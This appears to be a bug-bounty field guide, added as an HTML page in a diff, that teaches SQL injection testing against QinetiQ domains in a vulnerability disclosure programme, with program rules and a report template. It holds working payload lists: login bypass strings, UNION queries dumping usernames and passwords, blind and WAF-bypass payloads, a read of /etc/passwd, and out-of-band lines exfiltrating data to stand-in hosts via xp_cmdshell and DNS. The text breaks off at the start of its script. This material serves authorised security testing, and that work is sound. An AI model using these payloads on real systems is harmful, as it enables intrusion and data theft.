@@ -1,0 +1,1005 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>QinetiQ VDP Field Manual - SQL Injection Guide</title>
+    <link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'%3E%3Ctext x='10' y='70' font-size='70' fill='%236fb37f'%3E⌐■-■%3C/text%3E%3C/svg%3E">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: radial-gradient(circle at 25% 40%, #0c0f14, #030507);
+            color: #b3e4c5;
+            font-family: 'Fira Code', 'Courier New', 'IBM Plex Mono', 'Source Code Pro', monospace;
+            line-height: 1.55;
+            padding: 2rem 1rem;
+            position: relative;
+        }
+
+        body::before {
+            content: "";
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: repeating-linear-gradient(
+                0deg,
+                rgba(0, 20, 0, 0.08) 0px,
+                rgba(0, 20, 0, 0.08) 2px,
+                transparent 2px,
+                transparent 6px
+            );
+            pointer-events: none;
+            z-index: 1;
+        }
+
+        body::after {
+            content: "";
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            box-shadow: inset 0 0 50px rgba(0, 30, 0, 0.3);
+            pointer-events: none;
+            z-index: 1;
+        }
+
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            background: #0b0e12;
+            border: 1px solid #2a5c3e;
+            border-radius: 4px;
+            padding: 2rem;
+            box-shadow: 0 0 20px rgba(60, 180, 100, 0.08), 0 4px 12px rgba(0,0,0,0.6);
+            position: relative;
+            z-index: 2;
+        }
+
+        ::-webkit-scrollbar {
+            width: 8px;
+            background: #0f1918;
+        }
+        ::-webkit-scrollbar-thumb {
+            background: #2a5c3e;
+            border-radius: 0;
+        }
+
+        h1 {
+            font-size: 1.8rem;
+            margin-bottom: 0.5rem;
+            color: #d0ffb8;
+            border-left: 3px solid #6fb37f;
+            padding-left: 1rem;
+            text-shadow: 0 0 3px #3f9b5f;
+            letter-spacing: -0.3px;
+        }
+
+        .subhead {
+            color: #85b597;
+            margin-bottom: 2rem;
+            font-size: 0.85rem;
+            border-bottom: 1px dashed #2a5c3e;
+            padding-bottom: 0.8rem;
+            font-family: monospace;
+        }
+
+        .warning-banner {
+            background: #0e1416;
+            border-left: 4px solid #d4a76a;
+            padding: 1rem;
+            margin: 1rem 0;
+            border-radius: 0px;
+            font-size: 0.85rem;
+            box-shadow: inset 0 0 6px rgba(0,0,0,0.3);
+        }
+
+        .warning-banner a {
+            color: #e5c189;
+            text-decoration: none;
+            border-bottom: 1px dotted #e5c189;
+        }
+
+        .warning-banner a:hover {
+            color: #ffdfaa;
+            border-bottom: 1px solid #ffdfaa;
+        }
+
+        .rule-link {
+            cursor: pointer;
+            color: #7ecb9a;
+            text-decoration: none;
+            border-bottom: 1px dotted #3f8b60;
+        }
+
+        .rule-link:hover {
+            color: #b3f7cf;
+            border-bottom: 1px solid #7ecb9a;
+        }
+
+        h2 {
+            font-size: 1.3rem;
+            margin: 2rem 0 1rem 0;
+            color: #baf2cb;
+            border-left: 3px solid #5e9b72;
+            padding-left: 0.8rem;
+            letter-spacing: -0.2px;
+        }
+
+        h3 {
+            font-size: 1.1rem;
+            margin: 1.5rem 0 0.75rem;
+            color: #e8dba5;
+            font-weight: normal;
+            letter-spacing: -0.2px;
+        }
+
+        h4 {
+            font-size: 0.95rem;
+            margin: 1rem 0 0.5rem;
+            color: #b8e3c2;
+        }
+
+        .target-badge {
+            background: #0e171b;
+            border-left: 4px solid #7cb982;
+            padding: 0.7rem 1rem;
+            font-family: monospace;
+            margin: 1rem 0;
+            border-radius: 0px;
+            font-weight: bold;
+            color: #ace5c1;
+        }
+
+        code, pre {
+            background: #0c1117;
+            color: #cefbda;
+            font-family: 'Fira Code', 'Courier New', monospace;
+            font-size: 0.82rem;
+        }
+
+        pre {
+            padding: 1rem;
+            border-radius: 0px;
+            overflow-x: auto;
+            margin: 1.2rem 0;
+            border: 1px solid #2b5a42;
+            background: #0a0f10;
+            box-shadow: inset 0 0 8px rgba(0,0,0,0.2);
+        }
+
+        code {
+            background: #0e1a18;
+            padding: 0.2rem 0.4rem;
+            border-radius: 2px;
+        }
+
+        .note {
+            background: #0f181b;
+            border-left: 4px solid #e5c189;
+            padding: 1rem;
+            margin: 1.5rem 0;
+            border-radius: 0px;
+        }
+
+        table {
+            width: 100%;
+            border-collapse: collapse;
+            margin: 1rem 0;
+            background: #0b1214;
+            border: 1px solid #2a5c3e;
+        }
+
+        th, td {
+            border: 1px solid #2f5e46;
+            padding: 0.6rem;
+            text-align: left;
+            vertical-align: top;
+        }
+
+        th {
+            background: #101e1d;
+            color: #e0f7e8;
+            font-weight: normal;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            font-size: 0.7rem;
+        }
+
+        hr {
+            border: none;
+            height: 1px;
+            background: #2a5c3e;
+            margin: 2rem 0;
+        }
+
+        .appendix {
+            background: #0a1215;
+            border: 1px solid #2f5e46;
+            border-radius: 0px;
+            margin: 1.5rem 0;
+            overflow: hidden;
+        }
+
+        .appendix-header {
+            background: #12201f;
+            padding: 0.8rem 1rem;
+            cursor: pointer;
+            font-weight: bold;
+            color: #c1f0cf;
+            transition: background 0.2s;
+            font-family: monospace;
+        }
+
+        .appendix-header:hover {
+            background: #1e352f;
+        }
+
+        .appendix-header::before {
+            content: "> ";
+            display: inline-block;
+            transition: transform 0.2s;
+            color: #7cb982;
+        }
+
+        .appendix.open .appendix-header::before {
+            content: "↓ ";
+        }
+
+        .appendix-content {
+            display: none;
+            padding: 1rem;
+            border-top: 1px dashed #2f5e46;
+        }
+
+        .appendix.open .appendix-content {
+            display: block;
+        }
+
+        /* Cheat Sheet Modal Styles */
+        .modal {
+            display: none;
+            position: fixed;
+            z-index: 1000;
+            left: 0;
+            top: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0,0,0,0.95);
+            backdrop-filter: blur(4px);
+        }
+
+        .modal-content {
+            background: #0b0e12;
+            margin: 2rem auto;
+            padding: 2rem;
+            border: 2px solid #2a5c3e;
+            width: 90%;
+            max-width: 1100px;
+            max-height: 85vh;
+            overflow-y: auto;
+            position: relative;
+            font-family: 'Fira Code', monospace;
+            color: #b3e4c5;
+        }
+
+        .close-btn {
+            position: absolute;
+            top: 1rem;
+            right: 1.5rem;
+            font-size: 2rem;
+            cursor: pointer;
+            color: #d4a76a;
+        }
+
+        .close-btn:hover {
+            color: #ffdfaa;
+        }
+
+        .modal h3 {
+            color: #e8dba5;
+            margin-top: 1.2rem;
+            margin-bottom: 0.8rem;
+        }
+
+        .modal pre {
+            background: #0c1117;
+            font-size: 0.75rem;
+        }
+
+        .cheatsheet-btn {
+            background: #0e171b;
+            border: 1px solid #2a5c3e;
+            color: #7ecb9a;
+            padding: 0.5rem 1rem;
+            margin: 0.5rem 0.5rem 0 0;
+            cursor: pointer;
+            font-family: monospace;
+            font-size: 0.8rem;
+            transition: all 0.2s;
+        }
+
+        .cheatsheet-btn:hover {
+            background: #1e352f;
+            border-color: #7cb982;
+            color: #b3f7cf;
+        }
+
+        .button-group {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 0.5rem;
+            margin: 1rem 0;
+        }
+
+        .footer {
+            margin-top: 3rem;
+            text-align: center;
+            font-size: 0.7rem;
+            color: #557e6b;
+            border-top: 1px solid #2a5c3e;
+            padding-top: 1.5rem;
+            font-family: monospace;
+        }
+
+        .back-to-top {
+            display: inline-block;
+            margin-top: 0.75rem;
+            color: #6fa382;
+            text-decoration: none;
+            font-size: 0.7rem;
+            border-bottom: 1px dotted #557e6b;
+        }
+
+        .back-to-top:hover {
+            color: #b0e8c8;
+        }
+
+        a {
+            color: #b0ddc0;
+            text-decoration: none;
+        }
+
+        .container {
+            box-shadow: 0 0 0 1px #1d3f31, 0 4px 20px rgba(0,0,0,0.7);
+        }
+    </style>
+</head>
+<body>
+<div class="container">
+    <h1>QinetiQ VDP Field Manual</h1>
+    <div class="subhead">Guide 3: SQL Injection · Burp Suite · In-scope targets</div>
+
+    <div class="warning-banner">
+        <strong>⚠️ Rules for this program</strong><br>
+        • <a href="#rule-rate" class="rule-link">Max 10 requests per second per endpoint</a><br>
+        • <a href="#rule-header" class="rule-link">Add header: X-HackerOne-Researcher: your_h1_username</a><br>
+        • <a href="#rule-ua" class="rule-link">Custom User-Agent: qinetiqvdp&lt;your_h1_username&gt;</a><br>
+        • <a href="#rule-scanners" class="rule-link">Do NOT use automated scanners without rate limiting</a><br>
+        • <a href="#rule-access" class="rule-link">Do NOT modify data that isn't yours</a><br>
+        • <a href="#rule-delete" class="rule-link">Delete all data within one month of fix</a>
+    </div>
+
+    <div class="button-group">
+        <button class="cheatsheet-btn" id="targetCheatBtn">📘 Open Target-Specific Cheat Sheet</button>
+        <button class="cheatsheet-btn" id="generalCheatBtn">🗂️ Open General SQLi Cheat Sheet</button>
+    </div>
+
+    <h2>Burp Suite Controls – Quick Reference</h2>
+    <table>
+        <tr><th>What you want</th><th>Where to click</th></tr>
+        <tr><td>Turn intercept on/off</td><td><code>Proxy tab → Intercept sub-tab → Intercept is off/on button</code></td></tr>
+        <tr><td>Send a request to Repeater</td><td>Right-click request → <code>Send to Repeater</code></td></tr>
+        <tr><td>Find saved requests</td><td><code>Repeater</code> tab (top of Burp)</td></tr>
+        <tr><td>Modify a request</td><td>Click inside request box (left), type changes</td></tr>
+        <tr><td>Send modified request</td><td>Click <code>Send</code> button at top of Repeater</td></tr>
+        <tr><td>View the response</td><td>Right side of Repeater → <strong>Response</strong> box</td></tr>
+        <tr><td>Copy request/response</td><td>Right-click inside box → <code>Copy request</code> / <code>Copy response</code></td></tr>
+        <tr><td>Let a request go through</td><td><code>Forward</code> button in Intercept tab</td></tr>
+        <tr><td>See past requests</td><td><code>Proxy → HTTP History</code></td></tr>
+    </table>
+
+    <h2>Guide 3: SQL Injection on QinetiQ Domains</h2>
+    <div class="target-badge">🎯 Attack surface: Search bars, login forms, URL parameters, filters, sort/order parameters, API endpoints</div>
+    <p><strong>What we're looking for:</strong> SQL injection where user input is passed unsafely to a database query. This can lead to data theft, authentication bypass, and in severe cases, remote code execution.</p>
+
+    <h3>What is SQL Injection?</h3>
+    <p>SQLi happens when a web application puts user input directly into a SQL query without sanitizing it. You can change the query structure to make the database do things it shouldn't.</p>
+    <p><strong>Example vulnerable code:</strong></p>
+    <pre>SELECT * FROM users WHERE username = '$username' AND password = '$password'</pre>
+    <p><strong>If you enter:</strong> <code>admin' --</code> in the username field</p>
+    <p><strong>The query becomes:</strong> <code>SELECT * FROM users WHERE username = 'admin' -- ' AND password = 'anything'</code></p>
+    <p><strong>Result:</strong> The login succeeds without a valid password, because the <code>--</code> comments out the rest of the query.</p>
+
+    <h3>Why SQLi Pays Well</h3>
+    <p>SQL injection is one of the highest-paying vulnerability classes. On defense contractor assets like QinetiQ, a well-documented SQLi can range from <strong>$2,000 to $10,000+</strong> depending on what data you can access. The policy explicitly lists "data exfiltration" as a valid impact.</p>
+
+    <h3>Step 1: Find SQL Prone Parameters</h3>
+    <p>Look for any user input that likely interacts with a database:</p>
+    <pre>- URL parameters: /product?id=123, /user?name=john, /page?order=asc
+- POST body parameters: login forms, registration forms, search forms
+- Headers: User-Agent, Referer, X-Forwarded-For (sometimes logged to DB)
+- JSON/API parameters: {"userId": 123, "filter": "active"}
+- Sorting/filtering: /api/users?sort=name&order=desc
+- Date ranges: /reports?from=2024-01-01&to=2024-12-31</pre>
+
+    <h3>Step 2: The First Test — Break the Query</h3>
+    <p>The simplest test: add a single quote <code>'</code> to the parameter value.</p>
+    <pre>Original: /product?id=123
+Test: /product?id=123'</pre>
+    <p><strong>What to look for in the response:</strong></p>
+    <table>
+        <tr><th>Response pattern</th><th>What it means</th></tr>
+        <tr><td>SQL syntax error message</td><td>✅ Likely vulnerable</td></tr>
+        <tr><td>500 Internal Server Error</td><td>⚠️ Possibly vulnerable — investigate further</td></tr>
+        <tr><td>Blank page or missing content</td><td>⚠️ Might be blind SQLi</td></tr>
+        <tr><td>Normal page, no change</td><td>❌ Not vulnerable here (or properly escaped)</td></tr>
+    </table>
+
+    <h3>Step 3: Confirm with Boolean Logic</h3>
+    <p>If you get an error, test whether you can control the query logic:</p>
+    <pre>Original: /product?id=123
+Test A: /product?id=123 AND 1=1
+Test B: /product?id=123 AND 1=2
+
+If Test A returns the same as original, and Test B returns no result or error → vulnerable to boolean-based blind SQLi.</pre>
+
+    <h3>Step 4: Test for Union-Based Extraction</h3>
+    <p>If you see a database error that says something like "You have an error in your SQL syntax", try to determine the number of columns:</p>
+    <pre># Guess column count one by one
+/product?id=123 ORDER BY 1-- (works? try higher)
+/product?id=123 ORDER BY 2-- 
+/product?id=123 ORDER BY 3--
+...
+/product?id=123 ORDER BY 10-- (once you get an error, you know column count is previous number)
+
+# Then use UNION SELECT with that many columns
+/product?id=123 UNION SELECT 1,2,3,4,5,6--</pre>
+    <p><strong>If numbers appear in the response</strong>, replace them with database extraction queries:</p>
+    <pre>/product?id=123 UNION SELECT 1,database(),user(),version(),6,7--</pre>
+
+    <h3>Step 5: Blind SQL Injection — No Visible Errors</h3>
+    <p>Sometimes the page looks identical regardless of the query result, but the content length or timing changes. This is blind SQL injection.</p>
+
+    <p><strong>Boolean-based blind (content changes subtly):</strong></p>
+    <pre># Test if database name starts with 'q'
+/product?id=123 AND SUBSTRING(database(),1,1)='q' -- Should return normal content if true
+
+# Use Burp Intruder to brute force character by character
+# Attack type: Sniper, payloads: a,b,c,d,e,f,g,h,i,j,k,l,m,n,o,p,q,r,s,t,u,v,w,x,y,z,0-9</pre>
+
+    <p><strong>Time-based blind (sleep delays):</strong></p>
+    <pre># MySQL / PostgreSQL
+/product?id=123 AND (SELECT * FROM (SELECT(SLEEP(5)))a)--
+
+# Microsoft SQL Server
+/product?id=123; WAITFOR DELAY '00:00:05'--
+
+# Oracle
+/product?id=123 AND 123=DBMS_PIPE.RECEIVE_MESSAGE('R',5)</pre>
+    <p><strong>Measuring time:</strong> Use Burp Repeater and look at the response time. If a 5-second sleep causes a 5-second delay, you have time-based blind SQLi.</p>
+
+    <h3>Step 6: Extract Database Schema (Understand What's There)</h3>
+    <p>Once you confirm SQLi, map out the database to prove impact:</p>
+
+    <p><strong>MySQL/MariaDB:</strong></p>
+    <pre># List databases
+UNION SELECT NULL, schema_name, NULL FROM information_schema.schemata--
+
+# List tables in current database
+UNION SELECT NULL, table_name, NULL FROM information_schema.tables WHERE table_schema=database()--
+
+# List columns in a table
+UNION SELECT NULL, column_name, NULL FROM information_schema.columns WHERE table_name='users'--
+
+# Extract data
+UNION SELECT NULL, CONCAT(username,'|',password), NULL FROM users--</pre>
+
+    <p><strong>PostgreSQL:</strong></p>
+    <pre># List databases
+UNION SELECT NULL, datname, NULL FROM pg_database--
+
+# List tables
+UNION SELECT NULL, tablename, NULL FROM pg_tables--
+
+# List columns
+UNION SELECT NULL, column_name, NULL FROM information_schema.columns WHERE table_name='users'--</pre>
+
+    <p><strong>Microsoft SQL Server:</strong></p>
+    <pre># List databases
+UNION SELECT NULL, name, NULL FROM master..sysdatabases--
+
+# List tables
+UNION SELECT NULL, name, NULL FROM sysobjects WHERE xtype='U'--
+
+# List columns
+UNION SELECT NULL, column_name, NULL FROM information_schema.columns WHERE table_name='users'--</pre>
+
+    <p><strong>Oracle:</strong></p>
+    <pre># List tables
+UNION SELECT NULL, table_name, NULL FROM all_tables--
+
+# List columns
+UNION SELECT NULL, column_name, NULL FROM all_tab_columns WHERE table_name='USERS'--</pre>
+
+    <h3>Step 7: Authentication Bypass (Login Forms)</h3>
+    <p>Login forms are classic SQLi vectors. Try these payloads in username and password fields:</p>
+    <pre>Universal bypass (comments out password check):
+admin' --
+admin' #
+' OR '1'='1' --
+' OR 1=1 --
+admin' OR '1'='1' --
+
+Blind credential brute (time-based):
+admin' AND (SELECT * FROM (SELECT(SLEEP(5)))a) AND '1'='1</pre>
+
+    <h3>Step 8: Out-of-Band (OOB) SQLi</h3>
+    <p>For databases that support it, you can exfiltrate data via DNS requests (QinetiQ likely monitors this, so be careful):</p>
+    <pre># Microsoft SQL Server
+'; DECLARE @h varchar(8000); SELECT @h = 'ping -n 1 ' + (SELECT TOP 1 name FROM sysobjects) + '.your-server.com'; EXEC master.dbo.xp_cmdshell @h --
+
+# MySQL (requires load_file)
+SELECT LOAD_FILE(CONCAT('\\\\',(SELECT database()),'.your-server.com\\test.txt'))</pre>
+
+    <h3>What NOT to Do on QinetiQ</h3>
+    <pre>- Never use INSERT, UPDATE, DELETE, DROP, or TRUNCATE
+- Don't run heavy time-based payloads repeatedly (rate limit + impact)
+- Don't extract more data than needed for proof of concept
+- Don't use heavy recursion or Cartesian joins that could cause DoS
+- Don't use xp_cmdshell or similar on MSSQL (this runs OS commands)</pre>
+
+    <h3>What to Save</h3>
+    <pre>1. In Repeater, right-click request → Copy request
+2. Right-click response → Copy response (including any SQL error messages)
+3. Screenshot showing before/after or time delay
+4. The exact URL and parameter name
+5. A sample of extracted data (redact any real sensitive info before submitting to HackerOne)</pre>
+
+    <h3>Report Template</h3>
+    <pre>Title: Boolean-based blind SQL injection in [parameter] allows extraction of database contents
+
+Target: [specific URL]
+
+Steps to reproduce:
+1. Navigate to [page]
+2. Observe parameter [name] with value [example]
+3. Send request with: [original param]=[value] AND 1=1
+4. Observe normal response (product details appear)
+5. Send request with: [original param]=[value] AND 1=2
+6. Observe empty response or error
+7. Confirm by extracting first character of database name using substring
+
+Extracted example:
+Using payload: /endpoint?id=123 AND SUBSTRING(database(),1,1)='q'
+Response returns normal content (confirming 'q' as first character)
+
+Impact:
+A malicious user can extract all data from the database, including user credentials, contracts, personnel information, and other sensitive data belonging to QinetiQ and its clients.
+
+Suggested fix:
+Use parameterized queries / prepared statements. Never concatenate user input into SQL queries.</pre>
+
+    <hr>
+
+    <h2>SQL Injection Testing Tips for QinetiQ</h2>
+    <ul>
+        <li><strong>Use a proxy:</strong> Burp Repeater is perfect for manual SQLi testing</li>
+        <li><strong>Watch your rate limit:</strong> Time-based blind requires many requests, stay under 10/sec</li>
+        <li><strong>Look for JSON endpoints:</strong> REST APIs often pass JSON like <code>{"id":"123'"}</code></li>
+        <li><strong>Check all methods:</strong> GET, POST, PUT, PATCH, DELETE can all be vulnerable</li>
+        <li><strong>Test encoded values:</strong> <code>%27</code> (url-encoded quote), <code>%2527</code> (double-encoded)</li>
+        <li><strong>If you find one endpoint, test similar ones:</strong> Developers often copy-paste vulnerable code patterns</li>
+    </ul>
+
+    <div class="note">
+        <strong>📌 SQLi Severity Guide:</strong><br>
+        • Authentication bypass → High to Critical<br>
+        • Full database extraction → Critical<br>
+        • Limited data leak (e.g., session tokens) → Medium to High<br>
+        • Blind with no extraction → Usually Medium, but can chain with other issues<br>
+        • Time-based on low-traffic API → Medium to High
+    </div>
+
+    <!-- Appendices (same as before) -->
+    <h2 id="appendices">Appendices</h2>
+
+    <div id="rule-rate" class="appendix">
+        <div class="appendix-header">Rate Limiting: 10 requests/second</div>
+        <div class="appendix-content">
+            <p><strong>Why this matters:</strong> QinetiQ's policy explicitly limits traffic to 10 requests per second per endpoint. Exceeding this may trigger their WAF or IDS, get your IP blocked, or violate the program rules and void your safe harbor protection.</p>
+            <p><strong>How to stay compliant with SQLi testing:</strong></p>
+            <ul>
+                <li>Use Burp Repeater manually — don't use Intruder for blind SQLi without forced delays</li>
+                <li>For boolean-blind, set Intruder throttle to 200ms minimum</li>
+                <li>For time-based blind, add manual delays between tests (don't automate heavy time-based)</li>
+            </ul>
+            <a href="#" class="back-to-top">↑ Back to top</a>
+        </div>
+    </div>
+
+    <div id="rule-header" class="appendix">
+        <div class="appendix-header">Adding Headers in Burp: X-HackerOne-Researcher</div>
+        <div class="appendix-content">
+            <p><strong>Why this matters:</strong> Adding this header identifies your traffic as legitimate security research.</p>
+            <p><strong>How to add in Burp Repeater:</strong></p>
+            <ol>
+                <li>Right-click inside request panel → <strong>Add header</strong></li>
+                <li>Add: <code>X-HackerOne-Researcher: your_h1_username_here</code></li>
+            </ol>
+            <a href="#" class="back-to-top">↑ Back to top</a>
+        </div>
+    </div>
+
+    <div id="rule-ua" class="appendix">
+        <div class="appendix-header">Custom User-Agent: qinetiqvdp&lt;username&gt;</div>
+        <div class="appendix-content">
+            <p><strong>Format:</strong> <code>qinetiqvdp&lt;your_h1_username&gt;</code></p>
+            <p><strong>Example:</strong> <code>qinetiqvdpsec_researcher</code></p>
+            <a href="#" class="back-to-top">↑ Back to top</a>
+        </div>
+    </div>
+
+    <div id="rule-scanners" class="appendix">
+        <div class="appendix-header">Automated Scanners & Rate Limiting</div>
+        <div class="appendix-content">
+            <p><strong>SQLi scanners to avoid without throttling:</strong> sqlmap (extremely aggressive by default), jSQL Injection, Havij.</p>
+            <p><strong>If you use sqlmap, add these flags:</strong> <code>--delay=0.2 --random-agent --smart --batch</code></p>
+            <p><strong>Better approach:</strong> Manual testing first. Use sqlmap only to confirm and extract schema after you've manually found a vulnerability.</p>
+            <a href="#" class="back-to-top">↑ Back to top</a>
+        </div>
+    </div>
+
+    <div id="rule-access" class="appendix">
+        <div class="appendix-header">Access & Data Handling</div>
+        <div class="appendix-content">
+            <p><strong>For SQLi specifically:</strong></p>
+            <ul>
+                <li>Only extract enough data to prove impact (e.g., first few characters of database name, one sample row)</li>
+                <li>Do NOT dump entire tables</li>
+                <li>Do NOT modify data (no UPDATE, INSERT, DELETE)</li>
+                <li>If you access sensitive data, disclose it responsibly in your report and do not share it</li>
+            </ul>
+            <a href="#" class="back-to-top">↑ Back to top</a>
+        </div>
+    </div>
+
+    <div id="rule-delete" class="appendix">
+        <div class="appendix-header">Data Deletion Requirement</div>
+        <div class="appendix-content">
+            <p>Delete any extracted data within one month of fix. This includes Burp project files, saved responses, and notes containing database contents.</p>
+            <a href="#" class="back-to-top">↑ Back to top</a>
+        </div>
+    </div>
+
+    <div class="footer">
+        QinetiQ VDP · Follow the rules · Guide 3: SQL Injection · Click cheat sheet buttons for payload references
+    </div>
+</div>
+
+<!-- Modal for Target-Specific Cheat Sheet -->
+<div id="targetCheatModal" class="modal">
+    <div class="modal-content">
+        <span class="close-btn" id="closeTargetBtn">&times;</span>
+        <h2>🔹 QinetiQ Target-Specific SQLi Cheat Sheet</h2>
+        <p>Focus on these assets first. Prioritize authenticated areas if you have access.</p>
+
+        <h3>In-Scope Asset Patterns</h3>
+        <pre># Subdomain enumeration (find your targets)
+curl -s "https://crt.sh/?q=%.qinetiq.com&output=json" | jq -r '.[].name_value' | sort -u
+
+# Common QinetiQ portal patterns to test
+*.qinetiq.com
+*.qinetiq.net
+*.qinetiq.us
+*.qinetiq.co.uk</pre>
+
+        <h3>High-Value Parameter Types to Test</h3>
+        <pre>- /contract?id=123
+- /project?ref=PROJ-00001
+- /user/profile?userId=12345
+- /api/v1/orders?orderId=abc123
+- /search?q=test
+- /reports?from=2024-01-01&to=2024-12-31
+- /api/users?sort=id&order=asc
+- /login (username/password fields)
+- /account/verify?token=xxxx</pre>
+
+        <h3>Authentication Bypass (Login Forms)</h3>
+        <pre>username: admin' --
+password: anything
+
+username: ' OR '1'='1' --
+password: anything
+
+username: admin' OR '1'='1' --
+password: anything</pre>
+
+        <h3>First Extraction (Database Name)</h3>
+        <pre>MySQL/MariaDB:
+/product?id=123 UNION SELECT @@version,database(),user()--
+
+PostgreSQL:
+/product?id=123 UNION SELECT version(),current_database(),current_user--
+
+MSSQL:
+/product?id=123 UNION SELECT @@version,db_name(),suser_name()--</pre>
+
+        <h3>Time-Based for QinetiQ Blind Testing</h3>
+        <pre>MySQL: /product?id=123 AND (SELECT * FROM (SELECT(SLEEP(5)))a)--
+PostgreSQL: /product?id=123 AND (SELECT pg_sleep(5))--
+MSSQL: /product?id=123; WAITFOR DELAY '00:00:05'--
+Oracle: /product?id=123 AND 123=DBMS_PIPE.RECEIVE_MESSAGE('R',5)</pre>
+
+        <h3>Boolean-Based Blind</h3>
+        <pre>/product?id=123 AND 1=1   (normal content)
+/product?id=123 AND 1=2   (different or empty)
+
+# Character brute forcing (use Intruder)
+/product?id=123 AND SUBSTRING(database(),1,1)='a'</pre>
+
+        <h3>Out-of-Band (Use Sparingly)</h3>
+        <pre>MSSQL (if xp_cmdshell enabled):
+'; DECLARE @h varchar(8000); SELECT @h = 'ping -n 1 ' + (SELECT TOP 1 name FROM sysobjects) + '.collaborator.com'; EXEC master.dbo.xp_cmdshell @h --
+        
+MySQL (if load_file enabled):
+SELECT LOAD_FILE(CONCAT('\\\\',(SELECT database()),'.collaborator.com\\test'))</pre>
+    </div>
+</div>
+
+<!-- Modal for General SQLi Cheat Sheet -->
+<div id="generalCheatModal" class="modal">
+    <div class="modal-content">
+        <span class="close-btn" id="closeGeneralBtn">&times;</span>
+        <h2>🗂️ General SQL Injection Reference Sheet</h2>
+        <p>Database-agnostic and database-specific payloads. Keep this in your pocket.</p>
+
+        <h3>Detection (Simple)</h3>
+        <pre>'"
+'
+'
+;--
+--
+/* */
+%27
+%2527</pre>
+
+        <h3>Union-Based (Column Count Detection)</h3>
+        <pre>ORDER BY 1--
+ORDER BY 2--
+ORDER BY 3--
+ORDER BY 4--
+(continue until error, column count = previous number)
+
+UNION SELECT 1,2,3,4,5--
+UNION SELECT NULL,NULL,NULL--
+UNION SELECT 'a','b','c'--</pre>
+
+        <h3>Database Fingerprinting</h3>
+        <pre>MySQL: @@version, version(), database(), user()
+PostgreSQL: version(), current_database(), current_user
+MSSQL: @@version, db_name(), suser_name()
+Oracle: (SELECT banner FROM v$version), (SELECT global_name FROM global_name)
+SQLite: sqlite_version()</pre>
+
+        <h3>Boolean-Based Blind</h3>
+        <pre>AND 1=1
+AND 1=2
+OR 1=1
+OR 1=2
+' AND '1'='1
+' AND '1'='2
+' OR '1'='1' --
+' OR '1'='1' #</pre>
+
+        <h3>Time-Based (10 second examples)</h3>
+        <pre>MySQL: AND (SELECT * FROM (SELECT(SLEEP(10)))a)--
+PostgreSQL: AND (SELECT pg_sleep(10))--
+MSSQL: ; WAITFOR DELAY '00:00:10'--
+Oracle: AND 123=DBMS_PIPE.RECEIVE_MESSAGE('R',10)</pre>
+
+        <h3>Authentication Bypass</h3>
+        <pre>admin' --
+admin' #
+' OR '1'='1' --
+' OR 1=1 --
+admin' OR '1'='1' --
+admin' OR 1=1 --
+' OR '1'='1'/*
+' OR '1'='1'#
+' OR 1=1/*
+' OR 1=1#</pre>
+
+        <h3>MySQL Specific</h3>
+        <pre># List databases
+UNION SELECT schema_name FROM information_schema.schemata--
+
+# List tables in current db
+UNION SELECT table_name FROM information_schema.tables WHERE table_schema=database()--
+
+# List columns
+UNION SELECT column_name FROM information_schema.columns WHERE table_name='users'--
+
+# Extract data
+UNION SELECT CONCAT(username, ':', password) FROM users--
+
+# Load file (if permissions allow)
+UNION SELECT LOAD_FILE('/etc/passwd')--</pre>
+
+        <h3>PostgreSQL Specific</h3>
+        <pre># List databases
+UNION SELECT datname FROM pg_database--
+
+# List tables
+UNION SELECT tablename FROM pg_tables WHERE schemaname='public'--
+
+# List columns
+UNION SELECT column_name FROM information_schema.columns WHERE table_name='users'--
+
+# Extract data
+UNION SELECT username || ':' || password FROM users--</pre>
+
+        <h3>MSSQL Specific</h3>
+        <pre># List databases
+UNION SELECT name FROM master..sysdatabases--
+
+# List tables
+UNION SELECT name FROM sysobjects WHERE xtype='U'--
+
+# List columns
+UNION SELECT column_name FROM information_schema.columns WHERE table_name='users'--
+
+# Extract data
+UNION SELECT username + ':' + password FROM users--
+
+# Command execution (privilege required)
+EXEC xp_cmdshell 'whoami'--</pre>
+
+        <h3>Oracle Specific</h3>
+        <pre># List tables
+UNION SELECT table_name FROM all_tables--
+
+# List columns
+UNION SELECT column_name FROM all_tab_columns WHERE table_name='USERS'--
+
+# Extract data
+UNION SELECT username || ':' || password FROM users--
+
+# Version
+UNION SELECT banner FROM v$version--</pre>
+
+        <h3>SQLite Specific</h3>
+        <pre># List tables
+UNION SELECT name FROM sqlite_master WHERE type='table'--
+
+# List columns
+UNION SELECT sql FROM sqlite_master WHERE name='users'--
+
+# Extract data
+UNION SELECT username || ':' || password FROM users--</pre>
+
+        <h3>WAF Bypass</h3>
+        <pre># Encoding
+%2527 (double URL encode)
+%27 (single URL encode)
+%u0027 (Unicode)
+%252f%252a (encoded comment)
+
+# Case variation
+UnIoN sElEcT
+
+# Comment obfuscation
+/**/ (inline comment)
+/*!50000UNION*/ (MySQL conditional comment)
+
+# Whitespace alternatives
+%0a (newline)
+%0d (carriage return)
+%09 (tab)
+%0b (vertical tab)
+
+# String concatenation
+'sel' + 'ect'
+'se' 'le' 'ct' (MySQL)
+'se'||'le'||'ct' (Oracle/Postgres)</pre>
+
+        <h3>Extraction Helpers</h3>
+        <pre># Substring (various syntaxes)
+SUBSTRING(string,1,1)
+MID(string,1,1)
+SUBSTR(string,1,1)
+LEFT(string,1)
+RIGHT(string,1)
+
+# Length
+LENGTH(string)
+LEN(string)
+
+# Character conversion
+ASCII(string)
+ORD(string)
+UNICODE(string)
+
+# Comment characters (terminate query safely)
+--
+#
+%23
+/**/</pre>
+
+        <h3>Error Messages to Look For</h3>
+        <pre>MySQL: "You have an error in your SQL syntax"
+PostgreSQL: "PG::SyntaxError" or "ERROR: unterminated quoted string"
+MSSQL: "Unclosed quotation mark"
+Oracle: "ORA-01756: quoted string not properly terminated"
+SQLite: "near ... syntax error"</pre>
+    </div>
+</div>
+
+<script>
+    // Appendix toggle
